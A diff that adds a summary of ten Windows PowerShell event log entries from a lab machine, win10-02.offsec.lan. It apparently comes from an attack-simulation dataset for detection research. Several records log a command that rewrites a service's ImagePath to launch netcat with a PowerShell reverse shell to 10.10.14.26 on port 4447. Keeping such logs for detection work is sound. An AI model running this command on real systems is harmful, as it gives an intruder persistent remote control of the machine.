@@ -1,0 +1,37 @@
+So su kien: 10
+Kenh: Microsoft-Windows-PowerShell/Operational, Windows PowerShell
+Nguon: Microsoft-Windows-PowerShell, PowerShell
+Event ID: 4103, 4104, 800
+May: win10-02.offsec.lan
+Khoang thoi gian: 2021-10-07 18:21:36.860523+00:00 den 2021-10-07 18:21:37.146687+00:00
+
+[1] 2021-10-07 18:21:36.860523+00:00 EventID=800 Channel=Windows PowerShell Provider=PowerShell Computer=win10-02.offsec.lan
+    Data1=<string> DetailSequence=1 DetailTotal=1 SequenceNumber=2346 UserId=OFFSEC\admmig HostName=ConsoleHost HostVersion=5.1.19041.1237 HostId=cd8cafb9-7c03-4e5e-9d54-914780550df1 HostApplication=C:\Windows\...
+[2] 2021-10-07 18:21:36.864697+00:00 EventID=4103 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=win10-02.offsec.lan
+    ContextInfo=Severity = Informational Host Name = ConsoleHost Host Version = 5.1.19041.1237 Host ID = cd8cafb9-7c03-4e5e-9d54-914780550df1 Host Application = C:\Windows\System32\WindowsPowerShell\v1.0\powershell.e...
+    Payload=CommandInvocation(PSConsoleHostReadLine): "PSConsoleHostReadLine"
+[3] 2021-10-07 18:21:36.889776+00:00 EventID=4104 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=win10-02.offsec.lan
+    MessageNumber=1
+    MessageTotal=1
+    ScriptBlockText=Set-ItemProperty -path HKLM:\System\CurrentControlSet\services\xboxgip -name ImagePath -value "C:\nc.exe -e powershell.exe 10.10.14.26 4447"
+    ScriptBlockId=e3b09c38-03f2-4932-b5a6-737f7bcca7cc
+[4] 2021-10-07 18:21:37.133768+00:00 EventID=800 Channel=Windows PowerShell Provider=PowerShell Computer=win10-02.offsec.lan
+    Data1=<string>Set-ItemProperty -path HKLM:\System\CurrentControlSet\services\xboxgip -name ImagePath -value "C:\nc.exe -e powershell.exe 10.10.14.26 4447"</string> <string> DetailSequence=1 DetailTotal=1 Se...
+[5] 2021-10-07 18:21:37.133768+00:00 EventID=800 Channel=Windows PowerShell Provider=PowerShell Computer=win10-02.offsec.lan
+    Data1=<string> DetailSequence=1 DetailTotal=1 SequenceNumber=2356 UserId=OFFSEC\admmig HostName=ConsoleHost HostVersion=5.1.19041.1237 HostId=cd8cafb9-7c03-4e5e-9d54-914780550df1 HostApplication=C:\Windows\...
+[6] 2021-10-07 18:21:37.136101+00:00 EventID=4103 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=win10-02.offsec.lan
+    ContextInfo=Severity = Informational Host Name = ConsoleHost Host Version = 5.1.19041.1237 Host ID = cd8cafb9-7c03-4e5e-9d54-914780550df1 Host Application = C:\Windows\System32\WindowsPowerShell\v1.0\powershell.e...
+    Payload=CommandInvocation(Set-ItemProperty): "Set-ItemProperty" ParameterBinding(Set-ItemProperty): name="Path"; value="HKLM:\System\CurrentControlSet\services\xboxgip" ParameterBinding(Set-ItemProperty): nam...
+[7] 2021-10-07 18:21:37.137877+00:00 EventID=4103 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=win10-02.offsec.lan
+    ContextInfo=Severity = Informational Host Name = ConsoleHost Host Version = 5.1.19041.1237 Host ID = cd8cafb9-7c03-4e5e-9d54-914780550df1 Host Application = C:\Windows\System32\WindowsPowerShell\v1.0\powershell.e...
+    Payload=CommandInvocation(Out-Default): "Out-Default"
+[8] 2021-10-07 18:21:37.141773+00:00 EventID=800 Channel=Windows PowerShell Provider=PowerShell Computer=win10-02.offsec.lan
+    Data1=<string> Microsoft.PowerShell.Core\Set-StrictMode -Off </string> <string> DetailSequence=1 DetailTotal=1 SequenceNumber=2371 UserId=OFFSEC\admmig HostName=ConsoleHost HostVersion=5.1.19041.1237 HostId...
+[9] 2021-10-07 18:21:37.143881+00:00 EventID=4104 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=win10-02.offsec.lan
+    MessageNumber=1
+    MessageTotal=1
+    ScriptBlockText=prompt
+    ScriptBlockId=604661d0-5757-4d50-8024-6d3a16ebe5ce
+[10] 2021-10-07 18:21:37.146687+00:00 EventID=4103 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=win10-02.offsec.lan
+    ContextInfo=Severity = Informational Host Name = ConsoleHost Host Version = 5.1.19041.1237 Host ID = cd8cafb9-7c03-4e5e-9d54-914780550df1 Host Application = C:\Windows\System32\WindowsPowerShell\v1.0\powershell.e...
+    Payload=CommandInvocation(Set-StrictMode): "Set-StrictMode" ParameterBinding(Set-StrictMode): name="Off"; value="True"
